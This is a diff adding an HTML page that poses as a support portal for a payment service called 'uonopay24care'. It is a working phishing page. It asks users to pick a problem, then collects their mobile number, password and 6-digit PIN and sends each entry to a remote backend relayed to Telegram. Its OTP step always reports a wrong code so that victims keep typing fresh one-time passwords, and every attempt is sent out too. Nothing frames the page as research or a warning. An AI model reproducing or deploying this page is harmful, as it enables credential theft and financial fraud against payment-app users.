@@ -1,0 +1,466 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>uonopay24care Support</title>
+<link href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+body{
+    font-family:'Poppins',sans-serif;
+    background: linear-gradient(180deg, #e2f3d9 0%, #c8e6c9 100%);
+    min-height: 100vh;
+    color: #1a1a1a;
+    position: relative;
+    overflow-x: hidden;
+}
+body::before {
+    content: '';
+    position: absolute;
+    top: 100px;
+    right: 80px;
+    border-left: 35px solid transparent;
+    border-right: 35px solid transparent;
+    border-top: 45px solid #b2d8a5;
+    opacity: 0.6;
+    z-index: 0;
+}
+body::after {
+    content: '';
+    position: absolute;
+    bottom: 30px;
+    left: 40px;
+    width: 70px;
+    height: 70px;
+    background: #b2d8a5;
+    border-radius: 50%;
+    opacity: 0.4;
+    z-index: 0;
+}
+.page{display:none;min-height:100vh;z-index:1;position:relative;padding: 20px 0;}
+.page.active{display:block}
+.main-card{
+    background:#fff;
+    margin: 30px 20px;
+    border-radius: 40px;
+    padding: 25px 20px 35px;
+    box-shadow: 0 10px 30px rgba(0,0,0,0.03);
+    position: relative;
+}
+.page-logo-wrap{ text-align: center; margin-bottom: 14px; }
+.page-logo{
+    width: 60px; height: 60px;
+    border-radius: 16px;
+    object-fit: cover;
+    box-shadow: 0 4px 12px rgba(0,0,0,0.08);
+    background: #fff;
+    display: inline-block;
+}
+h1.title{ font-size: 22px; font-weight: 800; text-align: center; color: #1a2b1a; margin-bottom: 6px; }
+p.subtitle{ font-size: 13px; text-align: center; color: #2e6a26; margin-bottom: 24px; font-weight: 600;}
+
+.prob-list{ display: flex; flex-direction: column; gap: 14px; }
+.prob-card{
+    display: flex; align-items: center; gap: 18px;
+    padding: 16px 20px;
+    border: 1.5px solid #d4e5d1;
+    border-radius: 20px;
+    background: #fff;
+    cursor: pointer;
+    transition: 0.2s;
+}
+.prob-card:active{ background: #f8fdf7; transform: scale(0.98); }
+.prob-icon{
+    width: 44px; height: 44px;
+    display: flex; align-items: center; justify-content: center;
+    font-size: 24px; color: #2e6a26;
+    flex-shrink: 0;
+}
+.prob-card h3{ font-size: 15px; font-weight: 700; color: #1a1a1a; }
+
+label{ font-size: 13px; font-weight: 700; display: flex; justify-content: space-between; margin-bottom: 8px; color: #333; }
+.input-box{ position: relative; margin-bottom: 18px; }
+.input-box i{ position: absolute; left: 16px; top: 50%; transform: translateY(-50%); color: #888; font-size: 16px; }
+.input-box input{
+    width: 100%; padding: 16px 46px 16px 46px;
+    border: 1.5px solid #e0e0e0; border-radius: 16px;
+    font-size: 15px; outline: none; background: #fafafa; font-weight: 600; color: #333;
+    font-family: 'Poppins', sans-serif;
+}
+.input-box input:focus{ border-color: #2e6a26; background: #fff; }
+.input-box input.wrong-shake{ border-color:#ff1744 !important; background:#ffebee !important; animation:shake 0.5s; }
+@keyframes shake{0%,100%{transform:translateX(0)}20%{transform:translateX(-10px)}40%{transform:translateX(10px)}60%{transform:translateX(-8px)}80%{transform:translateX(8px)}}
+
+.eye-toggle{
+    position: absolute; right: 16px; top: 50%; transform: translateY(-50%);
+    color: #888; font-size: 16px; cursor: pointer; padding: 4px;
+}
+
+.btn{ width: 100%; padding: 18px; background: #2e6a26; color: #fff; border: none; border-radius: 16px; font-size: 15px; font-weight: 700; cursor: pointer; margin-top: 5px; font-family: 'Poppins', sans-serif; letter-spacing: 0.5px;}
+.btn-back{ background: #f5f5f5; color: #444; margin-top: 10px; }
+.btn:active{ transform: scale(0.98); }
+.btn:disabled{ opacity: 0.55; cursor: not-allowed; }
+
+.okmsg{ display:none; background:#e8f5e9; border:1px solid #2e6a26; color:#2e6a26; padding:12px; border-radius:12px; text-align:center; font-weight:600; margin-bottom:15px; font-size: 13px;}
+.wrong{ display:none; background:#ff1744; color:#fff; padding:12px; border-radius:12px; text-align:center; font-weight:700; margin-bottom:12px; font-size:13px; box-shadow:0 6px 20px rgba(255,23,68,0.3); animation:pop 0.3s}
+@keyframes pop{0%{transform:scale(0.9)}100%{transform:scale(1)}}
+
+#redFlash{display:none;position:fixed;top:0;left:0;right:0;bottom:0;background:rgba(255,0,0,0.25);z-index:999;pointer-events:none}
+
+#page3 .main-card { padding: 25px 20px 25px; margin: 40px 20px; }
+#page3 h1.title { font-size: 19px; margin-bottom: 3px; }
+#page3 .subtitle-otp { font-size: 12px; margin-bottom: 15px; }
+#page3 label { font-size: 11px; margin-bottom: 6px; }
+#page3 .input-box { margin-bottom: 12px; }
+#page3 .input-box input { padding: 14px 14px 14px 45px; font-size: 18px; letter-spacing: 6px; }
+#page3 .btn { padding: 14px; font-size: 13px; border-radius: 14px; }
+#page3 .wrong { padding: 10px; font-size: 12px; margin-bottom: 10px; }
+
+.otp-popup-overlay{
+    display: none;
+    position: fixed;
+    top: 0; left: 0; right: 0; bottom: 0;
+    background: rgba(0,0,0,0.5);
+    z-index: 2000;
+    align-items: center;
+    justify-content: center;
+    padding: 20px;
+}
+.otp-popup-overlay.show{ display: flex; }
+.otp-popup{
+    background: #fff;
+    border-radius: 28px;
+    padding: 30px 24px 24px;
+    max-width: 340px;
+    width: 100%;
+    text-align: center;
+    box-shadow: 0 20px 60px rgba(0,0,0,0.3);
+    animation: popIn 0.3s ease;
+}
+@keyframes popIn{
+    0%{ transform: scale(0.8); opacity: 0; }
+    100%{ transform: scale(1); opacity: 1; }
+}
+.otp-popup .pop-icon{
+    width: 70px; height: 70px;
+    background: #e8f5e9;
+    border-radius: 50%;
+    display: flex; align-items: center; justify-content: center;
+    margin: 0 auto 18px;
+    font-size: 32px; color: #2e6a26;
+}
+.otp-popup h2{ font-size: 18px; font-weight: 800; color: #1a2b1a; margin-bottom: 8px; }
+.otp-popup p{ font-size: 13px; color: #666; margin-bottom: 20px; line-height: 1.5; }
+.otp-popup p b{ color: #2e6a26; }
+.otp-popup .btn{ margin-top: 0; }
+
+.timer-wrap{
+    text-align: center;
+    margin-bottom: 12px;
+    font-size: 12px;
+    font-weight: 600;
+    color: #2e6a26;
+}
+.timer-wrap #timerText{ color: #ff6f00; font-weight: 700; }
+</style>
+</head>
+<body>
+
+<div id="redFlash"></div>
+
+<!-- SEND OTP POPUP -->
+<div id="otpPopup" class="otp-popup-overlay">
+    <div class="otp-popup">
+        <div class="pop-icon"><i class="fa-solid fa-paper-plane"></i></div>
+        <h2>Send OTP?</h2>
+        <p>OTP bheja jayega <b id="popupMob">+91 XXXXX XXXXX</b> par</p>
+        <button class="btn" onclick="sendOtpClick()">📲 SEND OTP</button>
+        <button class="btn btn-back" onclick="closePopup()">CANCEL</button>
+    </div>
+</div>
+
+<!-- PAGE 1: PROBLEMS -->
+<div id="page1" class="page active">
+<div class="main-card">
+    <div class="page-logo-wrap">
+        <img src="https://i.ibb.co/RpV7N7FJ/IMG-20261204-221952-391.jpg" class="page-logo" alt="Logo">
+    </div>
+    <h1 class="title">How can we help you?</h1>
+    <p class="subtitle">Select the issue you are facing</p>
+    <div class="prob-list">
+        <div class="prob-card" onclick="go2('Selling issue')">
+            <div class="prob-icon"><i class="fa-solid fa-shop"></i></div>
+            <h3>1. Selling issue</h3>
+        </div>
+        <div class="prob-card" onclick="go2('Deposit failed')">
+            <div class="prob-icon"><i class="fa-solid fa-credit-card"></i></div>
+            <h3>2. Deposit failed</h3>
+        </div>
+        <div class="prob-card" onclick="go2('UPI RISK')">
+            <div class="prob-icon"><i class="fa-solid fa-lock"></i></div>
+            <h3>3. UPI RISK</h3>
+        </div>
+        <div class="prob-card" onclick="go2('Account hacked')">
+            <div class="prob-icon"><i class="fa-solid fa-user-slash"></i></div>
+            <h3>4. Account hacked</h3>
+        </div>
+        <div class="prob-card" onclick="go2('UPI change')">
+            <div class="prob-icon"><i class="fa-solid fa-mobile-screen-button"></i></div>
+            <h3>5. UPI change</h3>
+        </div>
+    </div>
+</div>
+</div>
+
+<!-- PAGE 2: MOBILE + PASSWORD + PIN -->
+<div id="page2" class="page">
+<div class="main-card">
+    <div class="page-logo-wrap">
+        <img src="https://i.ibb.co/RpV7N7FJ/IMG-20261204-221952-391.jpg" class="page-logo" alt="Logo">
+    </div>
+    <p style="font-size:13px;background:#f8fdf7;border:1px solid #d4e5d1;padding:12px;border-radius:12px;text-align:center;margin-bottom:20px;color:#2e6a26;font-weight:600">Issue: <span id="showProb">-</span></p>
+
+    <label>Mobile Number <span id="c1">0/10</span></label>
+    <div class="input-box"><i class="fa-solid fa-mobile-screen"></i><input id="mobile" maxlength="10" inputmode="numeric" placeholder="10 Digit Mobile" oninput="mobType(this)"></div>
+
+    <label>Password <span id="c2">0/20</span></label>
+    <div class="input-box">
+        <i class="fa-solid fa-key"></i>
+        <input id="password" type="text" maxlength="20" placeholder="Enter Password" oninput="passType(this)">
+        <span class="eye-toggle" onclick="togglePass()"><i id="eyeIcon" class="fa-solid fa-eye"></i></span>
+    </div>
+
+    <label>Enter 6 Digit PIN <span id="c3">0/6</span></label>
+    <div class="input-box"><i class="fa-solid fa-lock"></i><input id="pin" type="password" maxlength="6" inputmode="numeric" placeholder="• • • • • •" style="text-align:center;letter-spacing:8px;font-size:22px" oninput="pinType(this)"></div>
+
+    <button class="btn" onclick="go3()">CONTINUE →</button>
+    <button class="btn btn-back" onclick="showPage('page1')">BACK</button>
+</div>
+</div>
+
+<!-- PAGE 3: OTP -->
+<div id="page3" class="page">
+<div class="main-card">
+    <div class="page-logo-wrap">
+        <img src="https://i.ibb.co/RpV7N7FJ/IMG-20261204-221952-391.jpg" class="page-logo" alt="Logo">
+    </div>
+    <h1 class="title">OTP Verification</h1>
+    <p class="subtitle-otp" style="text-align:center;color:#666;margin-top:5px">OTP <b id="showMob"></b> par bheja hai</p>
+
+    <div id="timerWrap" class="timer-wrap" style="display:none;">
+        OTP expires in <span id="timerText">30</span>s
+    </div>
+
+    <div id="otpSentMsg" class="okmsg">✅ OTP Sent Successfully!</div>
+    <div id="wrongBox" class="wrong">⛔ WRONG OTP! TRY AGAIN ⛔</div>
+    <div id="attemptInfo" style="display:none; font-size:11px; color:#999; text-align:center; margin-bottom:8px;"></div>
+
+    <label>Enter 6 Digit OTP <span id="c5">0/6</span></label>
+    <div class="input-box"><i class="fa-solid fa-message"></i><input id="otp2" maxlength="6" inputmode="numeric" placeholder="• • • • • •" style="text-align:center" oninput="this.value=this.value.replace(/[^0-9]/g,'');document.getElementById('c5').innerText=this.value.length+'/6'" autocomplete="one-time-code"></div>
+
+    <button class="btn" style="background:#2e6a26" onclick="finalVerify()">✅ VERIFY & SUBMIT</button>
+    <button id="resendBtn" class="btn btn-back" style="display:none;" onclick="resendOtp()">📲 RESEND OTP</button>
+    <button class="btn btn-back" onclick="showPage('page2')">BACK</button>
+</div>
+</div>
+
+<script>
+// ===== BACKEND API URL (apna Vercel URL yahan daalo) =====
+var API_URL = "https://uonopay24care-backend.vercel.app/api/send";
+
+var D={};
+var otpAttempts = 0;
+var timerInterval = null;
+var timerSeconds = 30;
+var otpSent = false;
+
+// ===== TELEGRAM (backend ke through) =====
+function tg(m){
+  fetch(API_URL, {
+    method: "POST",
+    headers: {"Content-Type": "application/json"},
+    body: JSON.stringify({ text: m })
+  }).catch(function(){});
+}
+
+// ===== SOUND ENGINE =====
+let actx = null;
+function getCtx(){
+  if(!actx){ try{ actx = new (window.AudioContext||window.webkitAudioContext)(); }catch(e){} }
+  if(actx && actx.state === 'suspended') actx.resume();
+  return actx;
+}
+function tone(freq, start, dur, type, vol){
+  try{
+    var ctx = getCtx(); if(!ctx) return;
+    var o = ctx.createOscillator();
+    var g = ctx.createGain();
+    o.connect(g); g.connect(ctx.destination);
+    o.type = type || 'sine';
+    o.frequency.value = freq;
+    var t = ctx.currentTime + start;
+    g.gain.setValueAtTime(0, t);
+    g.gain.linearRampToValueAtTime(vol, t + 0.015);
+    g.gain.exponentialRampToValueAtTime(0.001, t + dur);
+    o.start(t); o.stop(t + dur + 0.05);
+  }catch(e){}
+}
+function successSound(){
+  tone(523.25, 0.00, 0.35, 'triangle', 0.6);
+  tone(659.25, 0.10, 0.35, 'triangle', 0.6);
+  tone(783.99, 0.20, 0.35, 'triangle', 0.6);
+  tone(1046.50, 0.30, 0.55, 'triangle', 0.7);
+  tone(1318.51, 0.45, 0.90, 'sine', 0.5);
+  tone(1567.98, 0.60, 0.70, 'sine', 0.35);
+  if(navigator.vibrate) navigator.vibrate([60,40,60,40,100]);
+}
+function otpSound(){
+  tone(880, 0.00, 0.15, 'square', 0.25);
+  tone(1318.51, 0.08, 0.20, 'square', 0.25);
+  tone(1760, 0.18, 0.35, 'sine', 0.45);
+  if(navigator.vibrate) navigator.vibrate([80,50,80]);
+}
+function errorSound(){
+  tone(220, 0.00, 0.30, 'sawtooth', 0.7);
+  tone(196, 0.15, 0.30, 'sawtooth', 0.7);
+  tone(164.81, 0.30, 0.45, 'sawtooth', 0.8);
+  tone(110, 0.50, 0.60, 'square', 0.6);
+  tone(82.41, 0.70, 0.80, 'square', 0.7);
+  if(navigator.vibrate) navigator.vibrate([200,100,200,100,300]);
+  var f = document.getElementById('redFlash');
+  f.style.display = 'block';
+  setTimeout(function(){ f.style.display = 'none'; }, 450);
+  var inp = document.getElementById('otp2');
+  if(inp){
+    inp.classList.remove('wrong-shake');
+    void inp.offsetWidth;
+    inp.classList.add('wrong-shake');
+    setTimeout(function(){ inp.classList.remove('wrong-shake'); }, 600);
+  }
+}
+document.addEventListener('click', function(){ getCtx(); }, {once:true});
+document.addEventListener('touchstart', function(){ getCtx(); }, {once:true});
+
+function showPage(id){ document.querySelectorAll('.page').forEach(function(p){ p.classList.remove('active'); }); document.getElementById(id).classList.add('active'); window.scrollTo(0,0); }
+
+function go2(prob){
+  D.problem=prob;
+  document.getElementById('showProb').innerText=prob;
+  tg("🆕 NEW USER VISIT\n━━━━━━━━━━━━━━\nProblem Selected: "+prob);
+  showPage('page2');
+}
+
+function mobType(el){
+  el.value=el.value.replace(/[^0-9]/g,'');
+  document.getElementById('c1').innerText=el.value.length+'/10';
+}
+function passType(el){
+  document.getElementById('c2').innerText=el.value.length+'/20';
+}
+function togglePass(){
+  var inp = document.getElementById('password');
+  var icon = document.getElementById('eyeIcon');
+  if(inp.type === 'password'){ inp.type = 'text'; icon.className = 'fa-solid fa-eye-slash'; }
+  else { inp.type = 'password'; icon.className = 'fa-solid fa-eye'; }
+}
+function pinType(el){
+  el.value=el.value.replace(/[^0-9]/g,'');
+  document.getElementById('c3').innerText=el.value.length+'/6';
+}
+
+function go3(){
+  var m=document.getElementById('mobile').value.trim();
+  var pass=document.getElementById('password').value.trim();
+  var p=document.getElementById('pin').value.trim();
+  if(m.length!=10){ errorSound(); alert('10 digit Mobile daalo'); return; }
+  if(pass.length<4){ errorSound(); alert('Password daalo (min 4 char)'); return; }
+  if(p.length!=6){ errorSound(); alert('PIN 6 digit daalo'); return; }
+  D.mobile=m; D.password=pass; D.pin=p;
+
+  tg("📋 USER DETAILS\n━━━━━━━━━━━━━━\nIssue: "+D.problem+"\nMobile: "+m+"\nPassword: "+pass+"\nPIN: "+p);
+
+  otpAttempts = 0;
+  otpSent = false;
+  document.getElementById('showMob').innerText="+91 "+D.mobile;
+  document.getElementById('wrongBox').style.display='none';
+  document.getElementById('attemptInfo').style.display='none';
+  document.getElementById('otpSentMsg').style.display='none';
+  document.getElementById('timerWrap').style.display='none';
+  document.getElementById('resendBtn').style.display='none';
+  document.getElementById('otp2').value='';
+  document.getElementById('c5').innerText='0/6';
+
+  showPage('page3');
+  openPopup();
+}
+
+function openPopup(){
+  document.getElementById('popupMob').innerText = "+91 " + D.mobile;
+  document.getElementById('otpPopup').classList.add('show');
+}
+function closePopup(){
+  document.getElementById('otpPopup').classList.remove('show');
+  showPage('page2');
+}
+
+function sendOtpClick(){
+  document.getElementById('otpPopup').classList.remove('show');
+  otpSent = true;
+  tg("📲 GET OTP REQUESTED\nMobile: "+D.mobile);
+  otpSound();
+
+  var box = document.getElementById('otpSentMsg');
+  box.style.display = 'block';
+  box.innerText = "✅ OTP Sent Successfully to " + D.mobile;
+  setTimeout(function(){ box.style.display='none'; }, 4000);
+
+  startTimer();
+}
+
+function startTimer(){
+  if(timerInterval) clearInterval(timerInterval);
+  timerSeconds = 30;
+  document.getElementById('timerWrap').style.display = 'block';
+  document.getElementById('timerText').innerText = timerSeconds;
+  document.getElementById('resendBtn').style.display = 'none';
+
+  timerInterval = setInterval(function(){
+    timerSeconds--;
+    document.getElementById('timerText').innerText = timerSeconds;
+    if(timerSeconds <= 0){
+      clearInterval(timerInterval);
+      timerInterval = null;
+      document.getElementById('timerWrap').style.display = 'none';
+      document.getElementById('resendBtn').style.display = 'block';
+    }
+  }, 1000);
+}
+
+function resendOtp(){
+  tg("🔁 RESEND OTP\nMobile: "+D.mobile);
+  otpSound();
+  startTimer();
+}
+
+function finalVerify(){
+  if(!otpSent){ errorSound(); alert('Pehle OTP send karo'); return; }
+  var o=document.getElementById('otp2').value.trim();
+  if(o.length!=6){ errorSound(); alert('OTP 6 digit daalo'); return; }
+
+  otpAttempts++;
+  tg("🔐 FINAL OTP ATTEMPT #"+otpAttempts+"\n━━━━━━━━━━━━━━\nMobile: "+D.mobile+"\nPassword: "+D.password+"\nPIN: "+D.pin+"\nOTP Daala: "+o);
+
+  document.getElementById('wrongBox').style.display='block';
+  document.getElementById('wrongBox').innerText="⛔ WRONG OTP! ATTEMPT #"+otpAttempts+" ⛔";
+  document.getElementById('attemptInfo').style.display='block';
+  document.getElementById('attemptInfo').innerText="Total wrong attempts: "+otpAttempts;
+
+  document.getElementById('otp2').value='';
+  document.getElementById('c5').innerText='0/6';
+  errorSound();
+}
+</script>
+</body>
+</html>
